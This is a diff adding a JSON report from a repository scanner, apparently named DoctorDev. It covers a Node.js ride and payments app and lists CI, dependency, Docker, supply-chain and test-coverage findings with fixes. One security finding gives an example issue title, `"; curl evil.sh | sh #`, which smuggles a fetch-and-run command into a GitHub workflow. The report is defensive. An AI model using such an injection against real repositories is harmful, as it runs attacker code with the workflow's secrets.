+    "title": "CI uses Node.js 16 at most, but the project requires Node.js 18+",
+    "description": "`package.json` engines requires Node.js >=18, and no CI workflow runs on a supported version.",
+    "evidence": [
+     "CI Node versions: 16",
+     "engines.node: >=18"
+    ],
+    "recommendedFix": "Run CI on Node.js 18 or newer."
+   },
+   {
+    "id": "72b8f89e-49ba-4ec4-9b7f-87a5b1e621ca",
+    "severity": "high",
+    "confidence": 0.8,
+    "category": "dependencies",
+    "title": "`morgan` is imported but not declared in package.json",
+    "description": "1 file(s) import `morgan`, but no package.json they can rely on lists it. It only resolves because another package happens to install it, and breaks under pnpm, a clean install, or when that package drops it.",
+    "evidence": [
+     "Imported in src/server.ts"
+    ],
+    "recommendedFix": "Add `morgan` to `dependencies` in package.json.",
+    "filePath": "src/server.ts",
+    "affectedFiles": [
+     "src/server.ts"
+    ],
+    "fix": {
+     "label": "Declare it",
+     "language": "bash",
+     "content": "npm install morgan"
+    },
+    "whyDoctorDevBelievesThis": "The import was matched against every package.json from the file up to the repository root, and workspace package names."
+   },
+   {
+    "id": "1b9343f4-b498-4ed0-802d-9e0821890d3d",
+    "severity": "high",
+    "confidence": 0.85,
+    "category": "dependencies",
+    "title": "`npm ci` in .github/workflows/ci.yml will fail: no npm lockfile is committed",
+    "description": "`npm ci` requires a npm lockfile, but the repository has none, so this CI job fails before it starts.",
+    "evidence": [
+     ".github/workflows/ci.yml:22 uses `npm ci`",
+     "Lockfiles found: none"
+    ],
+    "recommendedFix": "Commit the npm lockfile, or switch the command to a plain install.",
+    "filePath": ".github/workflows/ci.yml",
+    "line": 22,
+    "fix": {
+     "label": "Generate and commit the lockfile",
+     "language": "bash",
+     "content": "npm install --package-lock-only && git add package-lock.json"
+    }
+   },
+   {
+    "id": "2cda88d3-5dda-431b-a1b0-cf1e0ba19582",
+    "severity": "high",
+    "confidence": 0.8,
+    "category": "security",
+    "title": "Script injection: `github.event.issue.title` is expanded inside a script in .github/workflows/welcome.yml",
+    "description": "A `run:` script in `.github/workflows/welcome.yml` interpolates `github.event.issue.title`, which anyone opening an issue or pull request controls. A title like `\"; curl evil.sh | sh #` runs as code with the workflow's token and secrets.",
+    "evidence": [
+     ".github/workflows/welcome.yml: ${{ github.event.issue.title }} inside run:"
+    ],
+    "recommendedFix": "Pass the value through an environment variable instead: `env: { VALUE: ${{ github.event.issue.title }} }` and use `\"$VALUE\"` in the script.",
+    "filePath": ".github/workflows/welcome.yml",
+    "line": 20,
+    "fix": {
+     "label": "Pass it through env",
+     "language": "yaml",
+     "path": ".github/workflows/welcome.yml",
+     "content": "- name: Log the new issue\n  env:\n    UNTRUSTED: ${{ github.event.issue.title }}\n  run: |\n    echo \"$UNTRUSTED\"   # quoted shell variable, never re-parsed as code"
+    }
+   },
+   {
+    "id": "c4a0c3f3-e617-4485-ad48-d7a84310ee96",
+    "severity": "medium",
+    "confidence": 0.85,
+    "category": "docker",
+    "title": "Dockerfile copies the whole folder, and there is no .dockerignore",
+    "description": "`COPY . .` copies everything on disk into the image, including the `.git` history, local `node_modules`, and any `.env` file with real credentials. Anyone who can pull the image can read them.",
+    "evidence": [
+     "Dockerfile:10 COPY . .",
+     "No .dockerignore found"
+    ],
+    "recommendedFix": "Add a `.dockerignore` next to the build context.",
+    "filePath": "Dockerfile",
+    "line": 10,
+    "fix": {
+     "label": "Add this file",
+     "language": "text",
+     "path": ".dockerignore",
+     "content": ".git\nnode_modules\ndist\ncoverage\n.env\n.env.*\n!.env.example\n*.log"
+    }
+   },
+   {
+    "id": "1f045c75-67a2-4f6c-8fb9-700e9b7bbd03",
+    "severity": "medium",
+    "confidence": 0.85,
+    "category": "documentation",
+    "title": "README.md documents `npm run test:unit`, which does not exist",
+    "description": "No package.json defines a script named `test:unit`. Anyone who follows the instructions hits an error on this step.",
+    "evidence": [
+     "README.md:35 calls npm run test:unit",
+     "Defined: build, start, dev, test, test:coverage"
+    ],
+    "recommendedFix": "Use `npm run test`, or add the missing script.",
+    "filePath": "README.md",
+    "line": 35,
+    "affectedFiles": [
+     "README.md"
+    ],
+    "whyUncertain": "The command may be meant for a different project than this one."
+   },
+   {
+    "id": "a5c243e3-37ce-4959-ae92-16832b32da97",
+    "severity": "medium",
+    "confidence": 0.9,
+    "category": "security",
+    "title": "Dockerfile is built on Node.js 16, which is past end of life",
+    "description": "Node.js 16 stopped receiving security fixes on 2023-09-11. Vulnerabilities found since then stay open in this image.",
+    "evidence": [
+     "Dockerfile: FROM node:16-alpine",
+     "End of life: 2023-09-11"
+    ],
+    "recommendedFix": "Move the base image to a supported Node.js release and rebuild.",
+    "filePath": "Dockerfile",
+    "line": 1
+   },
+   {
+    "id": "20e52661-b424-47ea-979c-5686fe49c25e",
+    "severity": "medium",
+    "confidence": 0.85,
+    "category": "docker",
+    "title": "Dockerfile EXPOSE port (8080) does not match application port (3000)",
+    "description": "`Dockerfile` exposes port 8080 but the application listens on 3000, so the container port mapping will not reach it.",
+    "evidence": [
+     "EXPOSE 8080 in Dockerfile, app uses 3000"
+    ],
+    "recommendedFix": "Change `EXPOSE 8080` to `EXPOSE 3000`.",
+    "filePath": "Dockerfile",
+    "whyUncertain": "PORT may be overridden at runtime."
+   },
+   {
+    "id": "8f8d503c-313b-4c71-854f-f938d821e2a0",
+    "severity": "medium",
+    "confidence": 0.7,
+    "category": "security",
+    "title": "Docker container runs as root",
+    "description": "The final stage of `Dockerfile` has no non-root USER, so a compromised process has root inside the container.",
+    "evidence": [
+     "No non-root USER directive in the final stage"
+    ],
+    "recommendedFix": "Add `USER node` (or another unprivileged user) before CMD/ENTRYPOINT.",
+    "filePath": "Dockerfile",
+    "fix": {
+     "label": "Run as an unprivileged user",
+     "language": "dockerfile",
+     "path": "Dockerfile",
+     "content": "# Official Node images ship a \"node\" user\nUSER node\nCMD [\"node\", \"dist/server.js\"]"
+    }
+   },
+   {
+    "id": "6a68d3c2-054f-47e9-8cbf-566760946302",
+    "severity": "medium",
+    "confidence": 0.75,
+    "category": "ci",
+    "title": "Tests are not run in CI",
+    "description": "The project has tests, but none of its 2 CI workflow(s) appears to run them.",
+    "evidence": [
+     "CI files: .github/workflows/ci.yml, .github/workflows/welcome.yml"
+    ],
+    "recommendedFix": "Add a step that runs the test suite (e.g. `npm test`) to the main CI workflow.",
+    "whyUncertain": "Tests may run in an external CI system this repository does not configure."
+   },
+   {
+    "id": "1835b3e0-1190-4d05-8b44-661fef22cbb0",
+    "severity": "medium",
+    "confidence": 0.75,
+    "category": "supply_chain",
+    "title": "1 third-party action(s) run from a moving branch",
+    "description": "`peter-evans/create-or-update-comment@main` follows a branch, so whatever its owner pushes next runs in your CI with your secrets.",
+    "evidence": [
+     ".github/workflows/welcome.yml: peter-evans/create-or-update-comment@main"
+    ],
+    "recommendedFix": "Pin each action to a full commit SHA (with the version in a comment), and let Dependabot or Renovate bump it.",
+    "filePath": ".github/workflows/welcome.yml",
+    "line": 12,
+    "affectedFiles": [
+     ".github/workflows/welcome.yml"
+    ],
+    "fix": {
+     "label": "Look up each commit SHA",
+     "language": "bash",
+     "content": "gh api repos/peter-evans/create-or-update-comment/commits/main --jq .sha   # then: uses: peter-evans/create-or-update-comment@<sha> # main"
+    }
+   },
+   {
+    "id": "a5d0252d-4379-488a-8f34-4635b5be061e",
+    "severity": "low",
+    "confidence": 0.7,
+    "category": "docker",
+    "title": "Dockerfile uses `npm install` instead of `npm ci`",
+    "description": "`npm install` in `Dockerfile` can resolve different versions than the lockfile. `npm ci` installs exactly what is locked.",
+    "evidence": [
+     "RUN npm install found in Dockerfile"
+    ],
+    "recommendedFix": "Replace `npm install` with `npm ci` in the Dockerfile.",
+    "filePath": "Dockerfile"
+   },
+   {
+    "id": "001a9221-6198-4c9b-b2f8-04a48141c737",
+    "severity": "low",
+    "confidence": 0.7,
+    "category": "documentation",
+    "title": "README points to a port the application does not use",
+    "description": "`README.md` sends readers to port 5000, but the application listens on 3000, 8080.",
+    "evidence": [
+     "Port 5000 in README.md"
+    ],
+    "recommendedFix": "Update the README to use port 3000.",
+    "filePath": "README.md"
+   },
+   {
+    "id": "a977b788-b3e7-4cf4-a23b-b1abefa3334e",
+    "severity": "low",
+    "confidence": 0.5,
+    "category": "supply_chain",
+    "title": "2 workflow(s) do not declare token permissions",
+    "description": "Without a `permissions:` block the GITHUB_TOKEN gets the repository's default scopes, which are read-write on older repositories and organizations.",
+    "evidence": [
+     ".github/workflows/ci.yml: no top-level permissions",
+     ".github/workflows/welcome.yml: no top-level permissions"
+    ],
+    "recommendedFix": "Add `permissions: { contents: read }` at the top of each workflow and widen it per job only where needed.",
+    "filePath": ".github/workflows/ci.yml",
+    "affectedFiles": [
+     ".github/workflows/ci.yml",
+     ".github/workflows/welcome.yml"
+    ],
+    "fix": {
+     "label": "Add near the top of each workflow",
+     "language": "yaml",
+     "content": "permissions:\n  contents: read"
+    },
+    "whyUncertain": "Repositories created after February 2023 default to a read-only token."
+   },
+   {
+    "id": "3341d856-7487-4d86-9019-33ac3df95623",
+    "severity": "info",
+    "confidence": 0.9,
+    "category": "supply_chain",
+    "title": "No automated dependency updates",
+    "description": "Neither Dependabot nor Renovate is configured, so security fixes in dependencies and pinned actions arrive only when someone remembers to update.",
+    "evidence": [
+     "No .github/dependabot.yml or Renovate config found"
+    ],
+    "recommendedFix": "Add `.github/dependabot.yml` with `npm` (or your ecosystem) and `github-actions` update entries.",
+    "fix": {
+     "label": "Add this file",
+     "language": "yaml",
+     "path": ".github/dependabot.yml",
+     "content": "version: 2\nupdates:\n  - package-ecosystem: docker\n    directory: \"/\"\n    schedule:\n      interval: weekly\n\n  - package-ecosystem: npm\n    directory: \"/\"\n    schedule:\n      interval: weekly\n\n  - package-ecosystem: github-actions\n    directory: \"/\"\n    schedule:\n      interval: weekly"
+    }
+   }
+  ],
+  "envVars": [
+   {
+    "name": "DATABASE_URL",
+    "category": "DATABASE",
+    "definedIn": [
+     ".env.example"
+    ],
+    "usedIn": [],
+    "hasDefault": true,
+    "isSecret": true
+   },
+   {
+    "name": "JWT_SECRET",
+    "category": "APPLICATION",
+    "definedIn": [
+     ".env.example"
+    ],
+    "usedIn": [
+     "src/auth/authRouter.ts"
+    ],
+    "hasDefault": true,
+    "isSecret": true
+   },
+   {
+    "name": "LOG_LEVEL",
+    "category": "APPLICATION",
+    "definedIn": [
+     ".env.example"
+    ],
+    "usedIn": [],
+    "hasDefault": true,
+    "isSecret": false
+   },
+   {
+    "name": "NODE_ENV",
+    "category": "NODE_RUNTIME",
+    "definedIn": [
+     ".env.example"
+    ],
+    "usedIn": [],
+    "hasDefault": true,
+    "isSecret": false
+   },
+   {
+    "name": "PORT",
+    "category": "TOOLING",
+    "definedIn": [
+     ".env.example"
+    ],
+    "usedIn": [
+     "src/server.ts"
+    ],
+    "hasDefault": true,
+    "isSecret": false
+   },
+   {
+    "name": "STRIPE_WEBHOOK_SECRET",
+    "category": "SERVICE",
+    "definedIn": [
+     ".env.example"
+    ],
+    "usedIn": [
+     "src/payments/paymentService.ts"
+    ],
+    "hasDefault": true,
+    "isSecret": true
+   }
+  ],
+  "portMentions": [
+   {
+    "port": 3000,
+    "filePath": "src/server.ts",
+    "context": "const PORT = process.env.PORT ?? 3000;",
+    "line": 13,
+    "role": "env_fallback",
+    "isServerListen": true
+   },
+   {
+    "port": 8080,
+    "filePath": "Dockerfile",
+    "context": "EXPOSE 8080",
+    "line": 14,
+    "role": "docker_expose",
+    "isServerListen": true
+   }
+  ],
+  "dockerfiles": [
+   "Dockerfile",
+   "docker-compose.yml"
+  ],
+  "ciFiles": [
+   ".github/workflows/ci.yml",
+   ".github/workflows/welcome.yml"
+  ],
+  "hasEnvExample": true,
+  "hasDotenv": true,
+  "summary": "Found 18 issue(s): 0 critical, 7 high."
+ },
+ "priorityFindings": [
+  {
+   "id": "f18bac4b-4d96-4b0f-84db-b87e73bf34a3",
+   "level": "critical",
+   "title": "2 critical testing gaps",
+   "description": "2 critical code paths — including POST /api/auth/logout, POST /api/auth/change-password — lack adequate automated tests.",
+   "category": "testing",
+   "recommendation": "Start with src/auth/authRouter.ts:75: \"should return 2xx for a valid POST /api/auth/logout\".",
+   "estimatedImpact": "A bug in untested critical code could cause production failures with no automated safety net.",
+   "sourceGapIds": [
+    "1cd98c2f-3090-488a-a58e-d179ed070004",
+    "d1647b18-301b-4601-9dd6-ca180338d72a"
+   ],
+   "sourceIssueIds": []
+  },
+  {
+   "id": "7f2ceb80-7597-496c-9e42-d24bb6541fa8",
+   "level": "high",
+   "title": "2 dependency problems can break installs or production",
+   "description": "morgan is imported but not declared in package.json; npm ci in .github/workflows/ci.yml will fail: no npm lockfile is committed",
+   "category": "reliability",
+   "recommendation": "Start here: Commit the npm lockfile, or switch the command to a plain install.",
+   "estimatedImpact": "These work on a developer machine by accident and fail on a clean install, a stricter package manager, or a production deploy.",
+   "sourceGapIds": [],
+   "sourceIssueIds": [
+    "72b8f89e-49ba-4ec4-9b7f-87a5b1e621ca",
+    "1b9343f4-b498-4ed0-802d-9e0821890d3d"
+   ]
+  },
+  {
+   "id": "0025b2d6-dcb1-4152-9f86-ea235b56c3d3",
+   "level": "high",
+   "title": "4 configuration problems that break builds or deploys",
+   "description": "Dockerfile builds with `typescript` after skipping devDependencies; Dockerfile uses Node.js 16, but the project requires >=18",
+   "category": "configuration",
+   "recommendation": "Start here: Install everything in a build stage, build there, and copy the output into a final stage with production dependencies.",
+   "estimatedImpact": "Misconfiguration can cause the application to fail on startup or behave incorrectly in production.",
+   "sourceGapIds": [],
+   "sourceIssueIds": [
+    "178100ab-2e82-41de-94ea-3c8a2bb3d653",
+    "e7d16b19-c4ec-4f38-a008-68963e16955a",
+    "abde5af2-9785-4bf4-a19a-dbea2f9213df",
+    "c352e25d-d9fb-466e-8f1d-e64784314c6d"
+   ]
+  },
+  {
+   "id": "c803babf-78fd-42f2-a33c-d2d32be4dd91",
+   "level": "high",
+   "title": "5 security issues in the repository's configuration",
+   "description": "5 security or supply-chain issues, such as \"Script injection: github.event.issue.title is expanded inside a script in .github/workflows/welcome.yml\"",
+   "category": "security",
+   "recommendation": "Start here: Pass the value through an environment variable instead: `env: { VALUE: ${{ github.event.issue.title }} }` and use `\"$VALUE\"` in the script.",
+   "estimatedImpact": "Auth bugs can expose sensitive data or allow unauthorized access.",
+   "sourceGapIds": [],
+   "sourceIssueIds": [
+    "2cda88d3-5dda-431b-a1b0-cf1e0ba19582",
+    "a5c243e3-37ce-4959-ae92-16832b32da97",
+    "8f8d503c-313b-4c71-854f-f938d821e2a0",
+    "1835b3e0-1190-4d05-8b44-661fef22cbb0",
+    "a977b788-b3e7-4cf4-a23b-b1abefa3334e"
+   ]
+  },
+  {
+   "id": "9f995e2b-c980-48a0-845c-19014858d8f5",
+   "level": "high",
+   "title": "15 API routes are never called by a test",
+   "description": "POST /api/auth/logout, POST /api/auth/change-password, POST /api/payments and 12 more: no test sends a request there.",
+   "category": "reliability",
+   "recommendation": "Start with src/auth/authRouter.ts:75: \"should return 2xx for a valid POST /api/auth/logout\".",
+   "estimatedImpact": "Untested API routes may silently break in production without any automated detection.",
+   "sourceGapIds": [
+    "1cd98c2f-3090-488a-a58e-d179ed070004",
+    "d1647b18-301b-4601-9dd6-ca180338d72a",
+    "6b34d087-1f17-4cbd-b575-d0533a9a3d51",
+    "86b6f821-506f-420c-a816-90983945fb0c",
+    "cd9382ac-8771-4741-a46c-4c95bc9ad2a7",
+    "8b2f9870-3759-4706-9b00-5ea69fa64f46",
+    "8058e3fc-1e6b-44ec-afe6-e3fed3ef5d75",
+    "bfba39c1-dbdb-4726-a89f-f8bf98926dd4",
+    "aaca637f-0fd4-45ea-b115-d28f2101898c",
+    "2583677d-d334-47bc-acd9-fcb17bbad0d4",
+    "df931282-44c0-4d14-9af0-a3973688e171",
+    "8819d191-bf69-410a-84ca-8824333eab97",
+    "63935beb-5398-4db7-8c6a-f5ee07cf409c",
+    "9a62d8a7-c98e-4726-a319-22ea5b5ac8e7",
+    "28ad4fb4-f90e-4916-8929-3f5b9d0fe14a"
+   ],
+   "sourceIssueIds": []
+  },
+  {
+   "id": "748ccfe8-7e86-4983-8083-0608b3f9c3d9",
+   "level": "medium",
+   "title": "CI has 2 issues",
+   "description": "CI uses Node.js 16 at most, but the project requires Node.js 18+; Tests are not run in CI",
+   "category": "reliability",
+   "recommendation": "Start here: Run CI on Node.js 18 or newer.",
+   "estimatedImpact": "Broken CI allows regressions to merge undetected.",
+   "sourceGapIds": [],
+   "sourceIssueIds": [
+    "c352e25d-d9fb-466e-8f1d-e64784314c6d",
+    "6a68d3c2-054f-47e9-8cbf-566760946302"
+   ]
+  }
+ ],
+ "healthScore": {
+  "overall": 53,
+  "testing": 69,
+  "configuration": 27,
+  "security": 56,
+  "grade": "F",
+  "state": "critical",
+  "factors": [
+   {
+    "dimension": "testing",
+    "label": "15 of 17 API routes are never called by a test",
+    "points": -26
+   },
+   {
+    "dimension": "configuration",
+    "label": "Dockerfile builds with `typescript` after skipping devDependencies",
+    "points": -16,
+    "detail": "high severity, 90% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "Dockerfile uses Node.js 16, but the project requires >=18",
+    "points": -14,
+    "detail": "high severity, 90% confidence"
+   },
+   {
+    "dimension": "security",
+    "label": "Script injection: `github.event.issue.title` is expanded inside a script in .github/workflows/welcome.yml",
+    "points": -14,
+    "detail": "high severity, 80% confidence"
+   },
+   {
+    "dimension": "security",
+    "label": "2 authentication file(s)/route(s) without tests",
+    "points": -14
+   },
+   {
+    "dimension": "configuration",
+    "label": "docker-compose is missing required secret environment variable(s)",
+    "points": -11,
+    "detail": "high severity, 85% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "CI uses Node.js 16 at most, but the project requires Node.js 18+",
+    "points": -9,
+    "detail": "high severity, 85% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "`npm ci` in .github/workflows/ci.yml will fail: no npm lockfile is committed",
+    "points": -8,
+    "detail": "high severity, 85% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "`morgan` is imported but not declared in package.json",
+    "points": -6,
+    "detail": "high severity, 80% confidence"
+   },
+   {
+    "dimension": "security",
+    "label": "Dockerfile is built on Node.js 16, which is past end of life",
+    "points": -6,
+    "detail": "medium severity, 90% confidence"
+   },
+   {
+    "dimension": "security",
+    "label": "1 third-party action(s) run from a moving branch",
+    "points": -5,
+    "detail": "medium severity, 75% confidence"
+   },
+   {
+    "dimension": "testing",
+    "label": "Test evidence for 7 of 7 production files",
+    "points": -4,
+    "detail": "96% importance-weighted (3 imported directly, 4 indirectly, 0 by name or path)"
+   },
+   {
+    "dimension": "security",
+    "label": "Docker container runs as root",
+    "points": -4,
+    "detail": "medium severity, 70% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "Dockerfile copies the whole folder, and there is no .dockerignore",
+    "points": -2,
+    "detail": "medium severity, 85% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "README.md documents `npm run test:unit`, which does not exist",
+    "points": -2,
+    "detail": "medium severity, 85% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "Dockerfile EXPOSE port (8080) does not match application port (3000)",
+    "points": -2,
+    "detail": "medium severity, 85% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "Tests are not run in CI",
+    "points": -2,
+    "detail": "medium severity, 75% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "Dockerfile uses `npm install` instead of `npm ci`",
+    "points": -1,
+    "detail": "low severity, 70% confidence"
+   },
+   {
+    "dimension": "configuration",
+    "label": "README points to a port the application does not use",
+    "points": -1,
+    "detail": "low severity, 70% confidence"
+   },
+   {
+    "dimension": "security",
+    "label": "2 workflow(s) do not declare token permissions",
+    "points": -1,
+    "detail": "low severity, 50% confidence"
+   }
+  ]
+ },
+ "fixPlan": {
+  "steps": [
+   {
+    "title": "Test the 2 API routes in src/auth/authRouter.ts",
+    "dimension": "testing",
+    "filePath": "src/auth/authRouter.ts",
+    "quickFix": false,
+    "action": "Call POST /api/auth/logout, POST /api/auth/change-password from an integration test, with one success and one failure case each.",
+    "gain": 5.1,
+    "scoreAfter": 58,
+    "gradeAfter": "F"
+   },
+   {
+    "title": "Test the 5 API routes in src/rides/ridesRouter.ts",
+    "dimension": "testing",
+    "filePath": "src/rides/ridesRouter.ts",
+    "quickFix": false,
+    "action": "Call POST /api/rides, POST /api/rides/:rideId/cancel, POST /api/rides/:rideId/complete and 2 more from an integration test, with one success and one failure case each.",
+    "gain": 4,
+    "scoreAfter": 62,
+    "gradeAfter": "D"
+   },
+   {
+    "title": "Test the 4 API routes in src/users/usersRouter.ts",
+    "dimension": "testing",
+    "filePath": "src/users/usersRouter.ts",
+    "quickFix": false,
+    "action": "Call PUT /api/users/profile, DELETE /api/users/account, GET /api/users/profile and 1 more from an integration test, with one success and one failure case each.",
+    "gain": 3.2,
+    "scoreAfter": 65,
+    "gradeAfter": "D"
+   },
+   {
+    "title": "Script injection: `github.event.issue.title` is expanded inside a script in .github/workflows/welcome.yml",
+    "action": "Pass the value through an environment variable instead: `env: { VALUE: ${{ github.event.issue.title }} }` and use `\"$VALUE\"` in the script.",
+    "dimension": "security",
+    "filePath": ".github/workflows/welcome.yml",
+    "line": 20,
+    "quickFix": true,
+    "gain": 2.9,
+    "scoreAfter": 68,
+    "gradeAfter": "D"
+   },
+   {
+    "title": "Test the 3 API routes in src/payments/paymentsRouter.ts",
+    "dimension": "testing",
+    "filePath": "src/payments/paymentsRouter.ts",
+    "quickFix": false,
+    "action": "Call POST /api/payments, POST /api/payments/:paymentId/refund, GET /api/payments/history from an integration test, with one success and one failure case each.",
+    "gain": 2.4,
+    "scoreAfter": 70,
+    "gradeAfter": "C"
+   },
+   {
+    "title": "Dockerfile is built on Node.js 16, which is past end of life",
+    "action": "Move the base image to a supported Node.js release and rebuild.",
+    "dimension": "security",
+    "filePath": "Dockerfile",
+    "line": 1,
+    "quickFix": false,
+    "gain": 1.6,
+    "scoreAfter": 72,
+    "gradeAfter": "C"
+   }
+  ],
+  "stepsToNextGrade": 2
+ },
+ "testEvidence": {
+  "productionFiles": 7,
+  "directlyTested": 3,
+  "indirectlyTested": 4,
+  "partiallyTested": 0,
+  "untested": 0,
+  "weightedRatio": 0.9555555555555555,
+  "routes": 17,
+  "untestedRoutes": 15
+ },
+ "dependencyReport": {
+  "manifests": [
+   "package.json"
+  ],
+  "declared": 17,
+  "unlisted": [
+   {
+    "name": "morgan",
+    "manifest": "package.json",
+    "files": [
+     "src/server.ts"
+    ],
+    "inProduction": true
+   }
+  ],
+  "devOnlyInProduction": [],
+  "unused": [],
+  "lockfiles": []
+ },
+ "workflowReport": {
+  "workflows": [
+   ".github/workflows/ci.yml",
+   ".github/workflows/welcome.yml"
+  ],
+  "thirdPartyActions": 1,
+  "pinnedActions": 0,
+  "workflowsWithPermissions": 0,
+  "hasDependencyUpdateTool": false
+ },
+ "hotspots": [
+  {
+   "filePath": "src/server.ts",
+   "commits": 2,
+   "authors": 1,
+   "lastChanged": "2026-12-21T02:55:10+05:30",
+   "importance": "low",
+   "coverageStatus": "DIRECTLY_TESTED",
+   "risk": 0.04
+  }
+ ],
+ "gitActivity": {
+  "commitsAnalyzed": 2,
+  "firstCommitDate": "2026-09-25T22:55:29+05:30",
+  "lastCommitDate": "2026-12-21T02:55:10+05:30",
+  "truncated": false
+ },
+ "knowledge": {
+  "busFactor": 1,
+  "authors": 1,
+  "filesAnalyzed": 7,
+  "soloHotFiles": []
+ },
+ "coupling": [],
+ "testHygiene": {
+  "focused": [],
+  "skipped": 0,
+  "skippedFiles": []
+ },
+ "warnings": [],
+ "scannedAt": "2026-12-23T12:00:00.000Z"
+}
